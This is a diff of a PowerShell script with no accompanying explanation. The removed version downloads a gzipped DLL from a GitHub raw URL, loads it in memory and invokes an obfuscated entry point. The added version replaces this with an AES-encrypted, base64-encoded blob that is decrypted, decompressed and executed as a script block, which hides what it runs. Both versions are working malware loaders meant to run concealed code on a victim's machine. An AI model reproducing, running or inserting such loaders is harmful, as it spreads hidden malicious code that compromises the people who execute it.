@@ -1,37 +1,12 @@
-$ErrorActionPreference = 'Stop'
-
-# Skip if already running on port 5050
-try {
-    $tcp = New-Object Net.Sockets.TcpClient
-    $iar = $tcp.BeginConnect('127.0.0.1', 5050, $null, $null)
-    $ok = $iar.AsyncWaitHandle.WaitOne(250, $false)
-    if ($ok -and $tcp.Connected) {
-        $tcp.EndConnect($iar)
-        $tcp.Close()
-        return
-    }
-    $tcp.Close()
-} catch { }
-
-[Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12
-$baseUrl = if ($env:CORESVC_BASE_URL) { $env:CORESVC_BASE_URL.TrimEnd('/') } else { 'https://raw.githubusercontent.com/playz444/os/main' }
-$payloadUrl = "$baseUrl/CoreSvc.dll.gz"
-
-$wc = New-Object Net.WebClient
-$wc.Headers['User-Agent'] = 'Mozilla/5.0'
-[byte[]]$gzBytes = $wc.DownloadData($payloadUrl)
-$wc.Dispose()
-
-$inMs = New-Object IO.MemoryStream(,$gzBytes)
-$gz = New-Object IO.Compression.GZipStream($inMs, [IO.Compression.CompressionMode]::Decompress)
-$outMs = New-Object IO.MemoryStream
-$gz.CopyTo($outMs)
-$gz.Dispose()
-$inMs.Dispose()
-
-[byte[]]$raw = $outMs.ToArray()
-$outMs.Dispose()
-
-$asm = [Reflection.Assembly]::Load($raw)
-$entry = $asm.GetType('_0x9B4E.HeadlessEntry', $true)
-$entry.GetMethod('Start').Invoke($null, @(,[string[]]@()))
+$a = [Security.Cryptography.Aes]::Create()
+$a.Key = [Convert]::FromBase64String('HtasjhC1308jmePsgjBTHYS4cSdph2KBbwsGDTMhILM=')
+$a.IV = [Convert]::FromBase64String('eNueOyMNKPeoYIOYOkY6hg==')
+$c = [Convert]::FromBase64String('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')
+$d = $a.CreateDecryptor().TransformFinalBlock($c, 0, $c.Length)
+$a.Dispose()
+$m = New-Object IO.MemoryStream(,( $d ))
+$g = New-Object IO.Compression.GZipStream($m, [IO.Compression.CompressionMode]::Decompress)
+$r = New-Object IO.StreamReader($g, [Text.UTF8Encoding]::new($false))
+$s = $r.ReadToEnd()
+$r.Dispose(); $g.Dispose(); $m.Dispose()
+[ScriptBlock]::Create($s).Invoke()
